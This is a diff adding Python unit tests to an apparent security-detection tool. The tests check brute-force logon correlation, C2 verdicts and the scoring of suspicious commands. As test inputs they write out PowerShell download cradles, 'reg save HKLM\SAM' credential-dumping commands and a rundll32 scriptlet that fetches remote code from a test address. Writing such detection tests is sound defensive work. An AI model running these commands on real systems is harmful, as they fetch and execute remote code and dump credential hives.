@@ -317,5 +317,106 @@ class HexNamedBinary(unittest.TestCase):                                # item 1
         self.assertNotIn("its own hash", f.summary)
 
 
+# ---- third review (batch 8): one class per item of codex-review-b7 --------------------
+class ABridgingReadingKeepsTheDisjointSum(unittest.TestCase):           # b8 item 1
+    """A reading that overlaps two disjoint ones must not collapse their sum."""
+
+    def test_the_heaviest_disjoint_readings_count(self):
+        import itertools
+        a = {"n": 3, "first": "2026-03-02T09:00:00", "last": "2026-03-02T09:02:00", "event_id": 4625}
+        b = dict(a, first="2026-03-02T09:20:00", last="2026-03-02T09:22:00")
+        c = dict(a, n=2, first="2026-03-02T09:01:00", last="2026-03-02T09:21:00")
+        for x, y, z in itertools.permutations((a, b, c)):
+            m = keys.merge_logon_groups(keys.merge_logon_groups([dict(x)], [dict(y)]), [dict(z)])
+            self.assertEqual([6], [g["n"] for g in m])
+        big = dict(c, n=9)                                       # one reading holding more wins
+        self.assertEqual([9], [g["n"] for g in keys.merge_logon_groups(keys.merge_logon_groups([a], [b]), [big])])
+
+    def test_the_brute_force_survives_a_bridging_reading(self):
+        a = [win("bob", "SRV1", 4625, 3, ip="10.1.1.7", ws="WKS7", at=i) for i in range(3)]
+        b = [win("bob", "SRV1", 4625, 3, ip="10.1.1.7", ws="WKS7", at=20 + i) for i in range(3)]
+        c = [win("bob", "SRV1", 4625, 3, ip="10.1.1.7", ws="WKS7", at=t) for t in (1, 21)]
+        ok = win("bob", "SRV1", 4624, 3, ip="10.1.1.7", ws="WKS7", at=30)
+        fs = found(_graph_of({WIN: a}, {WIN: b + [ok]}, {WIN: c}),
+                   "Successful logon as 'corp\\bob' from 10.1.1.7 after 6 failed")
+        self.assertEqual(["high"], [f.severity for f in fs])
+
+
+class PrintedSubexpressionsRun(unittest.TestCase):                     # b8 item 2
+    """$(...) inside a printed argument executes; a single-quoted one does not."""
+
+    def test_a_cradle_in_a_printed_subexpression_is_code(self):
+        sev = PowerShellTextIsNotCode()._sev
+        self.assertEqual(["high"], sev('Write-Output "$(iex (iwr https://example.org/a))"'))
+        self.assertEqual(["medium"], sev("Write-Output '$(iex (iwr https://example.org/a))'"))
+        self.assertEqual(["medium"], sev('Write-Output "iex (iwr https://example.org/script)"'))
+
+    def test_credential_dumping_in_a_printed_subexpression_is_found(self):
+        cred = CredentialDumpingOperands()._cred
+        for cmd in (r"Write-Output $(reg save HKLM\SAM C:\t\s.hiv)",
+                    r'Write-Output "$(reg save HKLM\SAM C:\t\s.hiv)"'):
+            self.assertEqual(["high"], [s for _, s in cred(cmd)], cmd)
+        for cmd in (r"Write-Output '$(reg save HKLM\SAM C:\t\s.hiv)'",
+                    r"Write-Output $(Get-Date) reg save HKLM\SAM C:\t\s.hiv"):
+            self.assertEqual([], cred(cmd), cmd)
+
+
+class AFileVerdictIsNoAddressVerdict(unittest.TestCase):               # b8 item 3
+    def test_a_known_bad_file_rule_does_not_make_c2(self):
+        (f,) = C2._about(C2._fuse(AnAddressCarriedIsNoVerdict()._data("Known Bad File Detected")), 3300)
+        self.assertEqual("high", f.severity)
+        self.assertNotIn("C2", f.title)
+
+    def test_every_path_reads_the_subject(self):
+        for t in ("Known Bad File Detected", "Malicious File Network Connection", "known_bad_file"):
+            self.assertFalse(keys.verdict_on_address(t), t)
+        for t in ("Known Bad IP", "Known Malicious IP Address", "Malicious Domain", "C2 address",
+                  "Malicious Outbound Connection"):
+            self.assertTrue(keys.verdict_on_address(t), t)
+        ents, _ = map_external({"External.edr": [{"n": {"ts": C2.T0, "host": "PC1", "dst_ip": "203.0.113.50",
+                                                       "severity": "high", "rule": "Known Bad File Detected"}}]},
+                               run_id="r", data_type="edr", label="x")
+        self.assertEqual([[]], [e.flags for e in ents if e.id == "ioc:ip:203.0.113.50"])
+        line = {"time": C2.T0, "hostname": "h", "level": "Alert", "module": "Filescan",
+                "message": "Known bad file detected", "score": 90, "remote_ip": "203.0.113.50",
+                "log_version": "v1.0.0"}
+        self.assertFalse(_thor_finding(line)["ip_verdict"])
+
+
+class WebDavByItsOperands(unittest.TestCase):                           # b8 item 4
+    def test_a_scriptlet_named_like_the_webdav_dll_is_still_a_fetch(self):
+        cmd = ("rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\";"
+               "document.write();GetObject(\"script:http://198.51.100.9/davclnt.sct\")")
+        self.assertEqual(["high"], AUrlIsNotADownload()._sev(cmd))
+        AUrlIsNotADownload().test_webdav_shapes_are_medium()
+
+
+class BruteForceScanIsLinear(unittest.TestCase):                        # b8 item 5
+    """A source failing 5 times every hour keeps every hour bucket; the scan of them
+    was quadratic (8k buckets: ~4.6 s)."""
+
+    def test_hourly_failures_without_and_with_a_success(self):
+        def run(n, success):
+            rows = [win("bob", "SRV1", 4625, 3, ip="10.1.1.7", ws="WKS7", at=60 * h, count=5) for h in range(n)]
+            if success:
+                rows.append(win("bob", "SRV1", 4624, 3, ip="10.1.1.7", ws="WKS7", at=60 * (n - 1) + 5))
+            ents, rels = map_agentic({WIN: rows}, run_id="r1")
+            g = schema.FusionGraph(case_id="c")
+            for e in ents:
+                g.upsert(e)
+            for r in rels:
+                schema.sanitize_relationship(r)
+                if r.src in g.entities and r.dst in g.entities:
+                    g.relate(r)
+            t = time.monotonic()
+            rules_identity.derive(g)
+            return time.monotonic() - t, found(g, "Successful logon as 'corp\\bob' from 10.1.1.7 after")
+        for success in (False, True):
+            (small, _), (big, fs) = run(2000, success), run(8000, success)
+            self.assertLess(big, 1.5, success)
+            self.assertLess(big, 8 * max(small, 0.02), success)  # ~4x for 4x the buckets, not ~16x
+            self.assertEqual(success, bool(fs))
+
+
 if __name__ == "__main__":
     unittest.main()
